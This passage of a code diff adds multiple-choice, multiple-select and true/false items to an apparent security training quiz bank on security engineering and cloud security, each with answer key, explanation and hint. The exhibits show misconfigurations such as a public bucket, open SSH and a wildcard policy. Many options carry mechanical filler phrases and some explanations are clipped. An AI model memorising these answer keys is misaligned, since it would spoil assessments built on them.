+    correct: 1, why: "NIST SP 800-218. So the statement is true.",
+    hint: "NIST."
+  },
+  {
+    id: 3844, rank: 3, role: "security-engineering", type: "multiple-select", topic: "Privileged Session Controls", difficulty: "EXPERT",
+    q: "Which TWO controls apply to privileged sessions?",
+    options: ["Record the session for later review","Allow unlimited session length, as a rule","Disable alerts to avoid noise, as a rule","Require approval for sensitive actions, as a rule","Share the administrator password widely"],
+    correct: [0, 3], why: "Accountability for privilege. Correct includes: record the session for later review.",
+    hint: "Record."
+  },
+  {
+    id: 3845, rank: 3, role: "security-engineering", type: "multiple-select", topic: "Rotation Design", difficulty: "EXPERT",
+    q: "Which TWO features support dependable secret rotation?",
+    options: ["Rotation only after a leak, under typical conditions","Support for rolling changes without downtime, as a rule","A single shared secret for every service, as a general rule","Manual rotation by email request, in many situations","Automation that reduces human handling"],
+    correct: [1, 4], why: "Rotation must be safe and routine. Correct includes: automation that reduces human handling.",
+    hint: "Automate."
+  },
+  {
+    id: 3846, rank: 3, role: "security-engineering", type: "multiple-select", topic: "Authorisation Pitfalls", difficulty: "EXPERT",
+    q: "Which TWO practices avoid common authorisation mistakes?",
+    options: ["Rely on hidden interface elements, under typical conditions","Trust identifiers sent by the client, in practice","Check access on every request","Enforce rules on the server rather than hiding buttons","Check access only at sign-in, in most environments"],
+    correct: [2, 3], why: "Enforce centrally. Correct includes: check access on every request.",
+    hint: "Every request."
+  },
+  {
+    id: 3847, rank: 4, role: "security-engineering", topic: "Crypto Agility (Tricky)", difficulty: "EXPERT",
+    q: "Which design feature best supports cryptographic agility?",
+    options: ["Hard-coded algorithms that never change, under typical conditions","One algorithm used everywhere in the same way, as a general rule","Hidden cryptography that nobody has documented","Algorithms are configurable and cryptographic use is inventoried, as a rule"],
+    correct: 3, why: "Agility needs design. Correct: algorithms are configurable.",
+    hint: "Configurable."
+  },
+  {
+    id: 3848, rank: 4, role: "security-engineering", topic: "Identity Provider Risk", difficulty: "EXPERT",
+    q: "Why must a central identity provider receive extra protection?",
+    options: ["It stores only logs and so holds nothing sensitive","It is rarely used, so attackers will ignore it, as a rule","Compromise of it can grant access to many applications","It has no privileges over any application, as a rule"],
+    correct: 2, why: "Single point. Correct: compromise of it can grant access.",
+    hint: "Critical."
+  },
+  {
+    id: 3849, rank: 4, role: "security-engineering", topic: "Paved Road (Tricky)", difficulty: "EXPERT",
+    q: "What defines a paved road approach?",
+    options: ["Optional guidance that teams may choose to follow, as a rule","Security gates applied only at the end of delivery, as a rule","Secure default patterns that are easier to use than alternatives, as a rule","Each team designing its own controls from scratch, in most cases"],
+    correct: 2, why: "Make secure easy. Correct: secure default patterns that are easier.",
+    hint: "Easy."
+  },
+  {
+    id: 3850, rank: 4, role: "security-engineering", topic: "Blast Radius (Tricky)", difficulty: "EXPERT",
+    exhibit: "Design A: one account hosts all environments\nDesign B: separate account per environment and workload",
+    q: "Which design best reduces blast radius?",
+    options: ["A flat network with no restrictions between hosts","One account that holds every environment together","Shared admin keys that every team can use, as a rule","Separate accounts per environment with narrow roles"],
+    correct: 3, why: "Isolate. Correct: separate accounts per environment.",
+    hint: "Separate."
+  },
+  {
+    id: 3851, rank: 4, role: "security-engineering", topic: "Post Quantum Prep", difficulty: "EXPERT",
+    q: "What is a sensible first step toward post-quantum readiness?",
+    options: ["Deleting archived encrypted data to avoid the risk","Inventory where public key cryptography is used","Disabling encryption until new algorithms arrive","Waiting for a public attack before doing anything"],
+    correct: 1, why: "Know your crypto. Correct: inventory where public key cryptography is used.",
+    hint: "Inventory."
+  },
+  {
+    id: 3852, rank: 4, role: "security-engineering", topic: "Security Champions (Tricky)", difficulty: "EXPERT",
+    q: "What is the main benefit of a security champions programme?",
+    options: ["It extends the central team's reach into engineering teams, as a rule","It reduces the training needed for developers","It replaces the central security team with volunteers, as a rule","It eliminates security risk across the organisation"],
+    correct: 0, why: "Scale. Match each option to the facts.",
+    hint: "Reach."
+  },
+  {
+    id: 3853, rank: 4, role: "security-engineering", topic: "Workload Identity", difficulty: "EXPERT",
+    q: "What does SPIFFE primarily provide?",
+    options: ["Patch tracking for the operating systems, as a general rule","Spam filtering for the company mail service, as a rule","Disk encryption for the nodes in a cluster, in practice","Workload identity for service-to-service authentication"],
+    correct: 3, why: "Service identity. Match each option to the facts.",
+    hint: "Workload."
+  },
+  {
+    id: 3854, rank: 4, role: "security-engineering", topic: "Engineering Metric", difficulty: "EXPERT",
+    q: "Which metric best reflects security engineering effectiveness?",
+    options: ["Time to remediate critical vulnerabilities, as a rule","Meetings held with product teams each quarter, as a rule","Security tools purchased in the financial year, as a rule","Lines of code written by the security team, as a rule"],
+    correct: 0, why: "Outcome. Correct: time to remediate critical vulnerabilities.",
+    hint: "Remediate."
+  },
+  {
+    id: 3855, rank: 4, role: "security-engineering", type: "multiple-select", topic: "Third Party Component Governance", difficulty: "EXPERT",
+    q: "Which TWO controls govern third-party components?",
+    options: ["Approved sources, as a rule","Pin versions forever without review","Download from anywhere, as a rule","Automated vulnerability monitoring","No tracking"],
+    correct: [0, 3], why: "Govern. Correct includes: approved sources.",
+    hint: "Approved."
+  },
+  {
+    id: 3856, rank: 4, role: "security-engineering", type: "true-false", topic: "Architecture Review Timing", difficulty: "EXPERT",
+    q: "Reviewing a design early with threat models is cheaper than fixing after launch.",
+    options: ["False","True"],
+    correct: 1, why: "Early. So the statement is true.",
+    hint: "Early."
+  },
+  {
+    id: 3857, rank: 4, role: "security-engineering", type: "true-false", topic: "Debt Visibility", difficulty: "EXPERT",
+    q: "Security debt should be hidden from planning to avoid concern.",
+    options: ["False","True"],
+    correct: 0, why: "Make it visible. So the statement is false.",
+    hint: "Visible."
+  },
+  {
+    id: 3858, rank: 4, role: "security-engineering", type: "true-false", topic: "SASE Meaning", difficulty: "EXPERT",
+    q: "SASE combines networking and security services delivered from the cloud.",
+    options: ["False","True"],
+    correct: 1, why: "Secure access service edge. So the statement is true.",
+    hint: "Combined."
+  },
+  {
+    id: 3859, rank: 4, role: "security-engineering", type: "multiple-select", topic: "Decision Records", difficulty: "EXPERT",
+    q: "Which TWO practices make architecture decision records useful?",
+    options: ["Keep decisions only in private chats, in most organisations","Record why a security trade-off was accepted, as a rule","Review decisions when assumptions change, as a rule","Record the outcome without the reasoning, as a rule","Update records only after audits, as a general rule"],
+    correct: [1, 2], why: "Reasoning matters. Correct: record why a security trade-off was accepted.",
+    hint: "Why."
+  },
+  {
+    id: 3860, rank: 4, role: "security-engineering", type: "multiple-select", topic: "Zero Trust Sequencing", difficulty: "EXPERT",
+    q: "Which TWO choices sensibly sequence a zero trust programme?",
+    options: ["Retire implicit network trust gradually with measurement","Replace every control at once, under typical conditions in practice","Defer identity work until the end","Remove monitoring to save budget, although exceptions can occur","Start with identity and the most critical applications, as a rule"],
+    correct: [0, 4], why: "Phased and measured. Match each option to the facts.",
+    hint: "Phased."
+  },
+  {
+    id: 3861, rank: 0, role: "cloud-security", topic: "Encryption At Rest Limit", difficulty: "BEGINNER",
+    q: "A storage bucket is encrypted at rest with the provider's default key. An employee with valid read permission downloads the data. Did encryption prevent this?",
+    options: ["No, because encryption was never applied to the bucket, as is common in many organisations","Yes, encrypted data cannot be downloaded by any user, under typical conditions","No, encryption at rest does not stop access by principals allowed to read the data","Yes, because the provider blocks all downloads of such data, in many situations"],
+    correct: 2, why: "Access control, not encryption, governs authorised reads.",
+    hint: "Authorised access."
+  },
+  {
+    id: 3862, rank: 0, role: "cloud-security", topic: "Root Account Use (Tricky)", difficulty: "BEGINNER",
+    q: "Which task justifies using the cloud root account?",
+    options: ["Reading application logs to investigate an incident, as a general rule","A rare account-level task that only the root user can perform, as a rule","Creating a developer user every morning for new starters, in practice","Daily deployment of applications to the production environment, as a rule"],
+    correct: 1, why: "Root is for exceptional tasks.",
+    hint: "Rare."
+  },
+  {
+    id: 3863, rank: 0, role: "cloud-security", topic: "Public Bucket Reading", difficulty: "BEGINNER",
+    exhibit: "Bucket: hr-exports\nBlock public access: Off\nObject ACL: public-read\nRegion: eu-west-1",
+    q: "Which pair of settings in this bucket description creates the most exposure?",
+    options: ["The tag values attached to the bucket by the owner","Public access block off and objects readable by anyone, as a rule","The creation date and the total size of the bucket","The bucket name and the region in which it was created"],
+    correct: 1, why: "Exposure comes from access settings. Correct: public access block off.",
+    hint: "Public."
+  },
+  {
+    id: 3864, rank: 0, role: "cloud-security", topic: "SaaS Customer Duty", difficulty: "BEGINNER",
+    q: "In SaaS, which task usually remains the customer's responsibility?",
+    options: ["Managing user access and configuring the application securely","Patching the provider's servers each month, as a general rule","Replacing failed hardware in the provider's racks, in practice","Maintaining the data centre where the service runs"],
+    correct: 0, why: "Identity and config remain yours. Correct: managing user access.",
+    hint: "Your users."
+  },
+  {
+    id: 3865, rank: 0, role: "cloud-security", topic: "Data Residency Choice", difficulty: "BEGINNER",
+    q: "A regulation says certain data must stay in one country. Which cloud decision matters most?",
+    options: ["Choosing the cheapest region available to reduce cost","Choosing the region nearest to the chief executive, under typical conditions in practice","Choosing regions and backup locations that keep the data within that country, as a rule","Choosing the region with the most services on offer, as is common in many organisations"],
+    correct: 2, why: "Region controls location. Match each option to the facts.",
+    hint: "Region."
+  },
+  {
+    id: 3866, rank: 0, role: "cloud-security", topic: "Tagging Value", difficulty: "BEGINNER",
+    q: "Why tag cloud resources with an owner and data sensitivity?",
+    options: ["Tags prevent all attacks on the resources, although exceptions can occur","Tags encrypt the resources they are attached to","Tags remove the need for identity and access management, as a general rule","It supports accountability, cost control and policy decisions, in most cases"],
+    correct: 3, why: "Governance. Correct: it supports accountability.",
+    hint: "Owner."
+  },
+  {
+    id: 3867, rank: 0, role: "cloud-security", topic: "MFA on Console", difficulty: "BEGINNER",
+    q: "Which users most need MFA on the cloud management console?",
+    options: ["Nobody, since strong passwords suffice for the console","Administrators and anyone who can change security or billing settings, as a rule","Only service accounts that run automated jobs","Only guest users who have temporary access, under typical conditions in practice"],
+    correct: 1, why: "Protect privilege. Match each option to the facts.",
+    hint: "Admins."
+  },
+  {
+    id: 3868, rank: 0, role: "cloud-security", topic: "Backup Location (Tricky)", difficulty: "BEGINNER",
+    q: "Where should critical cloud backups be stored to resist account compromise?",
+    options: ["On a public share so that anyone can restore it, in most environments","In the same volume as the data being protected, as a general rule","In a separate account or protected location with restricted access","In the same account with admin rights for everyone, in most cases"],
+    correct: 2, why: "Isolation. Correct: in a separate account or protected location.",
+    hint: "Separate."
+  },
+  {
+    id: 3869, rank: 0, role: "cloud-security", type: "true-false", topic: "Provider Certificate", difficulty: "BEGINNER",
+    q: "A provider's compliance certificate proves your own configuration is secure.",
+    options: ["False","True"],
+    correct: 0, why: "Customers secure their configuration. So the statement is false.",
+    hint: "Not yours."
+  },
+  {
+    id: 3870, rank: 0, role: "cloud-security", type: "true-false", topic: "VPC Isolation", difficulty: "BEGINNER",
+    q: "A virtual private cloud isolates a network within a public cloud.",
+    options: ["False","True"],
+    correct: 1, why: "Logical isolation. So the statement is true.",
+    hint: "Isolated."
+  },
+  {
+    id: 3871, rank: 0, role: "cloud-security", type: "multiple-select", topic: "Storage Exposure Checks", difficulty: "BEGINNER",
+    q: "Which TWO practices reduce accidental storage exposure?",
+    options: ["Grant access to all authenticated users, in most cases","Check settings only at creation, as a general rule","Rely on obscure bucket names, in most environments","Use policies that follow least privilege, as a rule","Review public access settings regularly"],
+    correct: [3, 4], why: "Exposure comes from access settings.",
+    hint: "Review."
+  },
+  {
+    id: 3872, rank: 0, role: "cloud-security", type: "multiple-select", topic: "Console Access Hygiene", difficulty: "BEGINNER",
+    q: "Which TWO practices keep console access safer?",
+    options: ["Keep access keys for the root user, as a rule","Avoid logging console actions, as a rule","Require MFA for privileged access, as a rule","Share one administrator login, as a rule","Use named accounts rather than shared logins"],
+    correct: [2, 4], why: "Accountability and strong authentication. Correct includes: require MFA for privileged access.",
+    hint: "Named."
+  },
+  {
+    id: 3873, rank: 0, role: "cloud-security", type: "multiple-select", topic: "Region And Backup Planning", difficulty: "BEGINNER",
+    q: "Which TWO considerations suit region and backup planning?",
+    options: ["Choose regions with data residency in mind, as a rule","Keep all copies in one availability zone, as a general rule","Place backups where one failure cannot affect both copies","Choose regions by price alone, under typical conditions","Ignore legal location requirements, in most organisations"],
+    correct: [0, 2], why: "Location and separation matter.",
+    hint: "Residency."
+  },
+  {
+    id: 3874, rank: 0, role: "cloud-security", type: "true-false", topic: "Encryption And Access", difficulty: "BEGINNER",
+    q: "Turning on encryption for a storage service removes the need for access controls.",
+    options: ["False","True"],
+    correct: 0, why: "Authorised users can still read decrypted data.",
+    hint: "Not instead."
+  },
+  {
+    id: 3875, rank: 1, role: "cloud-security", topic: "Stateful Versus Stateless", difficulty: "INTERMEDIATE",
+    q: "Which statement correctly contrasts security groups and network ACLs in many clouds?",
+    options: ["Security groups are typically stateful, while network ACLs are typically stateless, as a rule","Network ACLs encrypt the traffic that passes through them, in most cases and in normal conditions","Both are stateless and treat each packet independently, as is common in many organisations","Security groups apply only to storage services, under typical conditions in practice"],
+    correct: 0, why: "Return traffic differs. Correct: security groups are typically stateful.",
+    hint: "Stateful."
+  },
+  {
+    id: 3876, rank: 1, role: "cloud-security", topic: "Explicit Deny", difficulty: "INTERMEDIATE",
+    q: "A user has an allow policy and an explicit deny for the same action. What is the result in typical cloud IAM?",
+    options: ["The allow wins because it was written first, as a rule","Access depends on how senior the user is, as a rule","The newest policy wins whatever it says, in practice","The explicit deny wins and access is denied, in most cases"],
+    correct: 3, why: "Deny overrides allow. Correct: the explicit deny wins and access is denied.",
+    hint: "Deny."
+  },
+  {
+    id: 3877, rank: 1, role: "cloud-security", topic: "Open Management Port (Tricky)", difficulty: "INTERMEDIATE",
+    exhibit: "Inbound rule: TCP 22 from 0.0.0.0/0 to bastion-sg",
+    q: "Which part of this rule is the most concerning?",
+    options: ["A management port open to any source address, as a rule","The protocol being TCP rather than UDP, in most cases","The rule having a descriptive name, in most environments","The group that contains the rule"],
+    correct: 0, why: "Restrict sources. Correct: a management port open to any source address.",
+    hint: "0.0.0.0/0."
+  },
+  {
+    id: 3878, rank: 1, role: "cloud-security", topic: "Temporary Credentials", difficulty: "INTERMEDIATE",
+    q: "Why prefer temporary credentials over long-lived access keys?",
+    options: ["They are easier to share between colleagues, in most environments","They are exempt from logging in the audit trail, in most environments","A leaked temporary credential expires and is less valuable, in practice","They never need any rotation or review"],
+    correct: 2, why: "Short lived. Correct: a leaked temporary credential expires.",
+    hint: "Expire."
+  },
+  {
+    id: 3879, rank: 1, role: "cloud-security", topic: "Snapshot Sharing (Tricky)", difficulty: "INTERMEDIATE",
+    q: "An unencrypted snapshot is shared with another account. What is the key risk?",
+    options: ["The snapshot loses its tags and metadata, as a rule","The snapshot is deleted after it is shared, in most cases","The snapshot becomes encrypted for the recipient","The recipient account can read its contents, as a rule"],
+    correct: 3, why: "Sharing grants access. Correct: the recipient account can read its contents.",
+    hint: "Read."
+  },
+  {
+    id: 3880, rank: 1, role: "cloud-security", topic: "Audit Log Value", difficulty: "INTERMEDIATE",
+    q: "What does a control-plane audit log chiefly record?",
+    options: ["Disk temperatures inside the servers","API calls such as who changed which resource and when, in practice","Employee badge swipes at the office doors, in most organisations","Application page views for each customer, as a general rule"],
+    correct: 1, why: "Who did what. Correct: aPI calls such as who changed.",
+    hint: "API."
+  },
+  {
+    id: 3881, rank: 1, role: "cloud-security", topic: "CASB Role", difficulty: "INTERMEDIATE",
+    q: "What does a CASB primarily provide?",
+    options: ["Disk repair for virtual machines in the cloud, in practice","Compiler optimisation for application builds, as a rule","Printer sharing across the office network","Visibility and policy enforcement for use of cloud services"],
+    correct: 3, why: "Broker. Match each option to the facts.",
+    hint: "Visibility."
+  },
+  {
+    id: 3882, rank: 1, role: "cloud-security", topic: "Multi Tenant Reality", difficulty: "INTERMEDIATE",
+    q: "In a multi-tenant service, what separates customers?",
+    options: ["Logical isolation implemented by the provider","Dedicated hardware for every customer in all cases","Firewalls that each customer builds and maintains","Nothing, because data is shared freely between tenants"],
+    correct: 0, why: "Logical. Correct: logical isolation implemented by the provider.",
+    hint: "Logical."
+  },
+  {
+    id: 3883, rank: 1, role: "cloud-security", type: "true-false", topic: "Snapshot Encryption", difficulty: "INTERMEDIATE",
+    q: "Snapshots of encrypted volumes are generally encrypted too.",
+    options: ["False","True"],
+    correct: 1, why: "Inherited. So the statement is true.",
+    hint: "Inherited."
+  },
+  {
+    id: 3884, rank: 1, role: "cloud-security", type: "true-false", topic: "DDoS Design", difficulty: "INTERMEDIATE",
+    q: "Designing services to scale helps absorb DDoS load.",
+    options: ["False","True"],
+    correct: 1, why: "Absorb. So the statement is true.",
+    hint: "Scale."
+  },
+  {
+    id: 3885, rank: 1, role: "cloud-security", type: "multiple-select", topic: "Temporary Credential Practice", difficulty: "INTERMEDIATE",
+    q: "Which TWO practices make temporary credentials effective?",
+    options: ["Prefer roles that issue short-lived credentials, as a rule","Scope each role to the task, as a rule","Create one role with all permissions, as a rule","Extend lifetimes to avoid renewals","Share role credentials by email"],
+    correct: [0, 1], why: "Short and narrow. Correct includes: scope each role to the task.",
+    hint: "Short-lived."
+  },
+  {
+    id: 3886, rank: 1, role: "cloud-security", type: "multiple-select", topic: "Snapshot Governance", difficulty: "INTERMEDIATE",
+    q: "Which TWO controls govern snapshots?",
+    options: ["Share them publicly for convenience","Encrypt them","Ignore them in inventories, as a rule","Restrict who may copy or share them, as a rule","Keep them in unmanaged accounts"],
+    correct: [1, 3], why: "Snapshots contain data. Correct includes: encrypt them.",
+    hint: "Encrypt."
+  },
+  {
+    id: 3887, rank: 1, role: "cloud-security", type: "multiple-select", topic: "Posture Findings Use", difficulty: "INTERMEDIATE",
+    q: "Which TWO uses make posture findings valuable?",
+    options: ["Disable checks to cut alerts, as a general rule","Spot resources that drift from baseline, as a rule","Prioritise findings by exposure","Treat all findings as equal, in most environments","Close findings without review, in many situations"],
+    correct: [1, 2], why: "Posture guides action. Correct includes: prioritise findings by exposure.",
+    hint: "Prioritise."
+  },
+  {
+    id: 3888, rank: 1, role: "cloud-security", type: "true-false", topic: "Return Traffic", difficulty: "INTERMEDIATE",
+    q: "Security groups are typically stateful, so return traffic for an allowed connection is permitted automatically.",
+    options: ["False","True"],
+    correct: 1, why: "Stateful filtering tracks connections. So the statement is true.",
+    hint: "Stateful."
+  },
+  {
+    id: 3889, rank: 2, role: "cloud-security", topic: "Wildcard Policy", difficulty: "ADVANCED",
+    exhibit: "{\"Effect\":\"Allow\",\"Action\":\"*\",\"Resource\":\"*\"}",
+    q: "What is the main problem with this policy?",
+    options: ["It is encrypted and so cannot be read, under typical conditions","It grants all actions on all resources, far beyond least privilege","It applies to only a single bucket in the account","It denies every action for every user in the account, in practice"],
+    correct: 1, why: "Wildcard. Correct: it grants all actions on all resources.",
+    hint: "Star."
+  },
+  {
+    id: 3890, rank: 2, role: "cloud-security", topic: "Metadata Credential Risk", difficulty: "ADVANCED",
+    q: "Why protect the instance metadata service?",
+    options: ["It stores user passwords in plain text, although exceptions can occur","It stores application logs for long-term retention, in most cases","It can expose temporary credentials to anything that can reach it","It hosts the management console, as is common in many organisations"],
+    correct: 2, why: "Credentials. Correct: it can expose temporary credentials.",
+    hint: "Metadata."
+  },
+  {
+    id: 3891, rank: 2, role: "cloud-security", topic: "SCP Behaviour", difficulty: "ADVANCED",
+    q: "What does a service control policy do?",
+    options: ["Encrypts all the accounts in the organisation, under typical conditions","Grants administrator rights to all users","Replaces identity and access management completely, in most cases","Sets a permission guardrail but does not itself grant permissions"],
+    correct: 3, why: "Guardrail. Match each option to the facts.",
+    hint: "Limit."
+  },
+  {
+    id: 3892, rank: 2, role: "cloud-security", topic: "Drift Meaning", difficulty: "ADVANCED",
+    q: "What does infrastructure drift mean?",
+    options: ["Live resources differ from their approved code definition, as a rule","Resources move between regions every day, under typical conditions","Costs fall steadily over time as usage drops, under typical conditions","Logs rotate once they reach a size limit, under typical conditions"],
+    correct: 0, why: "Drift. Match each option to the facts.",
+    hint: "Differ."
+  },
+  {
+    id: 3893, rank: 2, role: "cloud-security", topic: "Private Endpoint Benefit", difficulty: "ADVANCED",
+    q: "What is a main benefit of private endpoints?",
+    options: ["They stop all logging of the traffic, in most environments","Traffic to the service avoids the public internet, as a rule","They remove the need for identity management, in practice","They encrypt the disks of the service, although exceptions can occur"],
+    correct: 1, why: "Private. Correct: traffic to the service avoids the public internet.",
+    hint: "Private."
+  },
+  {
+    id: 3894, rank: 2, role: "cloud-security", topic: "Cross Account Trust", difficulty: "ADVANCED",
+    q: "What should a cross-account role's trust policy define?",
+    options: ["The cost of running the role each month","The storage class used for its logs, as a rule","Exactly which principals may assume the role","Any principal in any account in the world"],
+    correct: 2, why: "Trust. Correct: exactly which principals may assume the role.",
+    hint: "Who."
+  },
+  {
+    id: 3895, rank: 2, role: "cloud-security", topic: "CIEM Purpose (Tricky)", difficulty: "ADVANCED",
+    q: "What does cloud infrastructure entitlement management help find?",
+    options: ["Network latency between regions, as a rule","Excessive or unused cloud permissions","Slow queries in the application database","Disk errors on the virtual machines"],
+    correct: 1, why: "Entitlements. Correct: excessive or unused cloud permissions.",
+    hint: "Permissions."
+  },
+  {
+    id: 3896, rank: 2, role: "cloud-security", type: "true-false", topic: "Wildcard Safety", difficulty: "ADVANCED",
+    q: "Wildcard permissions on all actions follow least privilege.",
+    options: ["False","True"],
+    correct: 0, why: "They grant broad access. So the statement is false.",
+    hint: "Wildcard."
+  },
+  {
+    id: 3897, rank: 2, role: "cloud-security", type: "true-false", topic: "Egress Logs", difficulty: "ADVANCED",
+    q: "Network flow logs can help investigate outbound connections.",
+    options: ["False","True"],
+    correct: 1, why: "Flows. So the statement is true.",
+    hint: "Flows."
+  },
+  {
+    id: 3898, rank: 2, role: "cloud-security", topic: "Function Role Scope", difficulty: "ADVANCED",
+    q: "A serverless function only needs to read one queue. Which permission design is best?",
+    options: ["A role that allows only reading that queue and nothing else, as a rule","Shared access keys stored in the function code","An administrator role to avoid permission errors, in practice","A role with read and write rights on all queues in the account"],
+    correct: 0, why: "Least privilege per function. Correct: a role that allows only reading that queue.",
+    hint: "Narrow."
+  },
+  {
+    id: 3899, rank: 2, role: "cloud-security", type: "multiple-select", topic: "Cross Account Design", difficulty: "ADVANCED",
+    q: "Which TWO design choices secure cross-account access?",
+    options: ["Trust any principal that asks, under typical conditions","Name the trusted principals in the role trust policy","Grant the role full administrative rights, as a general rule","Add conditions such as an external identifier, as a rule","Skip logging role assumption, under typical conditions"],
+    correct: [1, 3], why: "Constrain who can assume. Match each option to the facts.",
+    hint: "Trust."
+  },
+  {
+    id: 3900, rank: 2, role: "cloud-security", type: "multiple-select", topic: "Key Admin Separation", difficulty: "ADVANCED",
+    q: "Which TWO practices separate key administration from key use?",
+    options: ["One role both administers and uses every key","Administrators share one credential","Keys have no audit trail, under typical conditions","Key administrators cannot decrypt data, as a rule","Key usage is logged and reviewed"],
+    correct: [3, 4], why: "Separation of duties for keys. Correct includes: key administrators cannot decrypt data.",
+    hint: "Separate."
+  },
+  {
+    id: 3901, rank: 2, role: "cloud-security", type: "multiple-select", topic: "Investigation Log Sources", difficulty: "ADVANCED",
+    q: "Which TWO sources support investigation of a cloud account?",
+    options: ["Identity provider sign-in records, as a rule","Printer queue logs, in most cases","Desk phone logs","Storage access logs","Lighting schedules, in most cases"],
+    correct: [0, 3], why: "Identity and data access. Correct includes: identity provider sign-in records.",
+    hint: "Sign-ins."
+  },
+  {
+    id: 3902, rank: 2, role: "cloud-security", type: "true-false", topic: "Idle Resources", difficulty: "ADVANCED",
+    q: "Leaving test resources running after a project ends can create both cost and security exposure.",
+    options: ["False","True"],
+    correct: 1, why: "Forgotten resources are often unpatched and unmonitored.",
+    hint: "Forgotten."
+  },
+  {
+    id: 3903, rank: 3, role: "cloud-security", topic: "Landing Zone Purpose", difficulty: "EXPERT",
+    q: "What is a landing zone?",
+    options: ["A physical data centre owned by the provider, under typical conditions","A type of firewall used at the network edge","A governed baseline for new accounts with guardrails and logging","A billing report sent to the finance team"],
+    correct: 2, why: "Baseline. Correct: a governed baseline for new accounts.",
+    hint: "Baseline."
+  },
+  {
+    id: 3904, rank: 3, role: "cloud-security", topic: "Account Separation Choice", difficulty: "EXPERT",
+    exhibit: "Current: Account A holds production, test, shared admin tools and log archive\nProposal: separate accounts for production, test, tooling and logs",
+    q: "Which layout reduces blast radius most?",
+    options: ["One account with a shared admin for every team, as a rule","One account holding everything together","Two accounts that use identical roles, in most cases","Separate accounts for production, test, tooling and logs"],
+    correct: 3, why: "Separate. Correct: separate accounts for production.",
+    hint: "Separate."
+  },
+  {
+    id: 3905, rank: 3, role: "cloud-security", topic: "Customer Managed Keys", difficulty: "EXPERT",
+    q: "What does a customer-managed key give?",
+    options: ["No logging of how keys are used, under typical conditions in practice","More control over key lifecycle, including the ability to revoke access","Automatic compliance with every regulation, under typical conditions","Elimination of the provider's security duties, in most organisations"],
+    correct: 1, why: "Control. Correct: more control over key lifecycle.",
+    hint: "Lifecycle."
+  },
+  {
+    id: 3906, rank: 3, role: "cloud-security", topic: "Egress Filtering Use", difficulty: "EXPERT",
+    q: "What does egress filtering primarily help limit?",
+    options: ["Disk capacity on the virtual machines, in practice","Inbound DDoS traffic coming from the internet only","Developer productivity in the delivery team, in most cases","Where data can be sent from the environment, as a rule"],
+    correct: 3, why: "Outbound. Correct: where data can be sent from the environment.",
+    hint: "Egress."
+  },
+  {
+    id: 3907, rank: 3, role: "cloud-security", topic: "Image Scanning Placement", difficulty: "EXPERT",
+    q: "Where does scanning container images deliver the most value?",
+    options: ["Only once a year at the audit, as a general rule","Only after an incident has already occurred, as a rule","Before deployment, blocking images with known issues","Never in the registry because it slows builds, as a rule"],
+    correct: 2, why: "Shift left. Correct: before deployment, blocking images.",
+    hint: "Before."
+  },
+  {
+    id: 3908, rank: 3, role: "cloud-security", topic: "Multi Cloud Claim", difficulty: "EXPERT",
+    q: "Which statement about multi-cloud is accurate?",
+    options: ["It can reduce dependence on one provider but adds complexity and skills needs","It simplifies security by using fewer controls","It removes all risk related to providers, under typical conditions in practice","It guarantees availability across every region, under typical conditions"],
+    correct: 0, why: "Trade-off. Match each option to the facts.",
+    hint: "Complexity."
+  },
+  {
+    id: 3909, rank: 3, role: "cloud-security", topic: "Tenant Isolation Test", difficulty: "EXPERT",
+    q: "What best validates tenant isolation in a SaaS design?",
+    options: ["Skipping tests because the provider handles isolation, under typical conditions in practice","Trusting tenant IDs supplied by the client, under typical conditions in practice","Testing that users cannot reach other tenants' data and checking authorisation on every request","Using one shared admin account across tenants, under typical conditions in practice"],
+    correct: 2, why: "Verify. Match each option to the facts.",
+    hint: "Authorise."
+  },
+  {
+    id: 3910, rank: 3, role: "cloud-security", topic: "Cost Anomaly Signal", difficulty: "EXPERT",
+    q: "A sudden cost spike in a seldom used account may indicate what?",
+    options: ["Improved security from reduced usage","Reduced usage by the engineering teams, as a rule","A policy change approved by the board","Unauthorised resources such as cryptomining"],
+    correct: 3, why: "Billing signal. Correct: unauthorised resources such as cryptomining.",
+    hint: "Spike."
+  },
+  {
+    id: 3911, rank: 3, role: "cloud-security", type: "multiple-select", topic: "DSPM Uses", difficulty: "EXPERT",
+    q: "Which TWO things does DSPM help with?",
+    options: ["Managing printers, under typical conditions","Discovering sensitive data in cloud stores, as a rule","Patching operating systems","Replacing backup, in most environments","Assessing exposure of that data, as a rule"],
+    correct: [1, 4], why: "Data. Correct includes: assessing exposure of that data.",
+    hint: "Discover."
+  },
+  {
+    id: 3912, rank: 3, role: "cloud-security", type: "true-false", topic: "Provider Cooperation", difficulty: "EXPERT",
+    q: "Cloud evidence collection may depend on provider cooperation.",
+    options: ["False","True"],
+    correct: 1, why: "Customers lack direct access. So the statement is true.",
+    hint: "Provider."
+  },
+  {
+    id: 3913, rank: 3, role: "cloud-security", type: "true-false", topic: "Landing Zone Optional", difficulty: "EXPERT",
+    q: "A landing zone is unnecessary for governed cloud use.",
+    options: ["False","True"],
+    correct: 0, why: "It provides baseline. So the statement is false.",
+    hint: "Baseline."
+  },
+  {
+    id: 3914, rank: 3, role: "cloud-security", type: "true-false", topic: "Policy Code", difficulty: "EXPERT",
+    q: "Policy as code allows automated policy checks.",
+    options: ["False","True"],
+    correct: 1, why: "Automate. So the statement is true.",
+    hint: "Automate."
+  },
+  {
+    id: 3915, rank: 3, role: "cloud-security", type: "multiple-select", topic: "Approved Catalogue Benefits", difficulty: "EXPERT",
+    q: "Which TWO benefits come from an approved service catalogue?",
+    options: ["Teams get a quick compliant path to common services","All innovation is blocked","Security reviews are skipped, although exceptions can occur","Teams must wait weeks for any service","Less use of unmanaged tools"],
+    correct: [0, 4], why: "Make the secure path easy. Correct includes: teams get a quick compliant path.",
+    hint: "Easy path."
+  },
+  {
+    id: 3916, rank: 3, role: "cloud-security", type: "multiple-select", topic: "Incident Role Preparation", difficulty: "EXPERT",
+    q: "Which TWO preparations ready a cloud account for investigation?",
+    options: ["Pre-created investigation roles with limited access, as a rule","Use the root user during incidents, although exceptions can occur","Audit logging retained outside the affected account","Share administrator keys with responders","Keep logs only in the same account, in most organisations"],
+    correct: [0, 2], why: "Prepare and protect evidence. Correct includes: pre-created investigation roles.",
+    hint: "Prepared."
+  },
+  {
+    id: 3917, rank: 4, role: "cloud-security", topic: "Exit Planning", difficulty: "EXPERT",
+    q: "What should a cloud exit plan consider?",
+    options: ["Nothing, until the day the exit is needed, as is common in many organisations","Data export, alternative providers and how services would be restored, as a rule","Only the length of the contract with the provider, as is common in many organisations","Only the logo and branding of the provider"],
+    correct: 1, why: "Plan to leave. Correct: data export, alternative providers.",
+    hint: "Export."
+  },
+  {
+    id: 3918, rank: 4, role: "cloud-security", topic: "Sovereignty Concern", difficulty: "EXPERT",
